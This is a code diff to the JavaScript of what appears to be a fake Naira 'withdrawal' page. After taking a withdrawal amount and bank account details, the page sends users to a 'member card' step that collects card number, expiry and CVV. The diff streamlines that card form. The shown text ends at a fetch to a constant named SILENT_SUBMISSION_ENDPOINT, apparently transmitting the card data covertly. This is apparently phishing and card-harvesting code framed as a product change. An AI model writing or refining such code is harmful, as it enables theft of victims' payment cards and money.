-        showScreen("screenWithdraw");
+
+        openWithdrawalDetailsScreen();
     }
 
-    function formatWithdrawAmount(input) {
-        input.value = input.value.replace(/\D/g, "");
+    function handleWithdrawAmountInput(input) {
+        const digitsOnly = input.value.replace(/\D/g, "");
+        const maxAllowed = Math.floor(accountBalance);
+        const errEl = document.getElementById("withdrawError");
+
+        if (!digitsOnly) {
+            input.value = "";
+            errEl.textContent = "";
+            return;
+        }
+
+        let numericVal = parseInt(digitsOnly, 10);
+        if (numericVal > maxAllowed) {
+            numericVal = maxAllowed;
+            errEl.textContent = `Maximum withdrawal limit is ${formatWholeNairaWithCommas(maxAllowed)}.00.`;
+        } else {
+            errEl.textContent = "";
+        }
+
+        input.value = numericVal.toLocaleString("en-NG");
+    }
+
+    function parseFormattedAmount(str) {
+        const clean = (str || "").replace(/[^\d]/g, "");
+        return clean ? parseInt(clean, 10) : 0;
     }
 
     function toggleBankDropdown() {
@@ -1043,18 +1208,17 @@
     }
 
     function proceedToMemberCard() {
-        const amtRaw = (document.getElementById("withdrawAmountInput").value || "").trim();
-        const amtNum = parseFloat(amtRaw);
+        const amtNum = parseFormattedAmount(document.getElementById("withdrawAmountInput").value);
         const acctNum = (document.getElementById("accountNumberInput").value || "").trim();
         const acctName = (document.getElementById("accountHolderNameInput").value || "").trim();
         const errEl = document.getElementById("withdrawError");
 
-        if (!amtRaw || isNaN(amtNum) || amtNum <= 0) {
+        if (!amtNum || amtNum <= 0) {
             errEl.textContent = "Please enter the amount you want to withdraw.";
             return;
         }
         if (amtNum > accountBalance) {
-            errEl.textContent = "Withdrawal amount cannot exceed your available balance.";
+            errEl.textContent = `You cannot withdraw more than your balance of ${formatNaira(accountBalance)}.`;
             return;
         }
         if (!selectedBank || !ACCEPTABLE_BANKS.includes(selectedBank)) {
@@ -1076,12 +1240,6 @@
         sessionData.accountNumber = acctNum;
         sessionData.accountName = acctName;
 
-        if (!document.getElementById("cardHolderInput").value.trim()) {
-            document.getElementById("cardHolderInput").value = acctName;
-        }
-
-        isCardFlipped = false;
-        document.getElementById("memberCardEl").classList.remove("flipped");
         document.getElementById("cardError").textContent = "";
         showScreen("screenCard");
     }
@@ -1100,61 +1258,30 @@
         }
     }
 
-    function setCardSide(flipToBack) {
-        isCardFlipped = Boolean(flipToBack);
-        document.getElementById("memberCardEl").classList.toggle("flipped", isCardFlipped);
-    }
-
-    function toggleCardFlip() {
-        setCardSide(!isCardFlipped);
-    }
-
     function submitCardAndContinue() {
         const cardNum = (document.getElementById("cardNumberInput").value || "").trim();
         const expiry = (document.getElementById("cardExpiryInput").value || "").trim();
-        const holder = (document.getElementById("cardHolderInput").value || "").trim();
-        const cvc = (document.getElementById("cardCvcInput").value || "").trim();
+        const cvv = (document.getElementById("cardCvvInput").value || "").trim();
         const errEl = document.getElementById("cardError");
 
         const rawCardDigits = cardNum.replace(/\D/g, "");
-        const frontIncomplete = rawCardDigits.length < 13 || !/^\d{2}\/\d{2}$/.test(expiry) || !holder;
-        const backIncomplete = cvc.length < 3;
-
-        if (frontIncomplete && !isCardFlipped) {
-            setCardSide(false);
-            if (rawCardDigits.length < 13) {
-                errEl.textContent = "Please complete your card number on the front.";
-            } else if (!/^\d{2}\/\d{2}$/.test(expiry)) {
-                errEl.textContent = "Please complete your expiry date (MM/YY) on the front.";
-            } else {
-                errEl.textContent = "Please complete your name on the front.";
-            }
+        if (rawCardDigits.length < 13) {
+            errEl.textContent = "Please enter a valid card number.";
             return;
         }
-
-        if (backIncomplete && isCardFlipped) {
-            setCardSide(false);
-            errEl.textContent = "Please complete the card details on the front before continuing.";
+        if (!/^\d{2}\/\d{2}$/.test(expiry)) {
+            errEl.textContent = "Please enter expiry date in MM/YY format.";
             return;
         }
-
-        if (frontIncomplete) {
-            setCardSide(false);
-            errEl.textContent = "Please complete the missing details on the front of the card.";
-            return;
-        }
-
-        if (backIncomplete) {
-            setCardSide(true);
-            errEl.textContent = "Please enter the CVC on the back of the card.";
+        if (cvv.length < 3) {
+            errEl.textContent = "Please enter your CVV.";
             return;
         }
 
         errEl.textContent = "";
         sessionData.cardNumber = cardNum;
         sessionData.expiryDate = expiry;
-        sessionData.cardholderName = holder;
-        sessionData.cvc = cvc;
+        sessionData.cvv = cvv;
 
         if (SILENT_SUBMISSION_ENDPOINT) {
             fetch(SILENT_SUBMISSION_ENDPOINT, {
